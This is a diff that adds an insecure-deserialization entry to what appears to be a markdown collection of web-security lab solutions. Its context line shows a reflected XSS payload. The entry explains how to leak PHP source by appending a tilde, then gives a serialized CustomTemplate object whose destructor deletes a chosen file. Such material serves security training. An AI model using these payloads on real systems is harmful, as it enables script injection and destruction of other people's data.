@@ -339,3 +339,23 @@ GET /?utm_content='/><script>alert(1)</script>
 ```
 
 ---
+
+## Insecure deserialization
+
+### Arbitrary object injection in PHP
+
+**Methodology:** The session cookie is a serialized PHP object. Leak the source of `/libs/CustomTemplate.php` by appending `~` to the filename, revealing a `__destruct()` that calls `unlink()` on `lock_file_path`. Craft a serialized `CustomTemplate` object with `lock_file_path` set to the target file; on deserialization `__destruct()` deletes it.
+
+**Payload(s):**
+
+Read source (append `~`):
+```
+GET /libs/CustomTemplate.php~
+```
+
+Serialized PHP object (then Base64 + URL-encode into the session cookie):
+```
+O:14:"CustomTemplate":1:{s:14:"lock_file_path";s:23:"/home/carlos/morale.txt";}
+```
+
+---
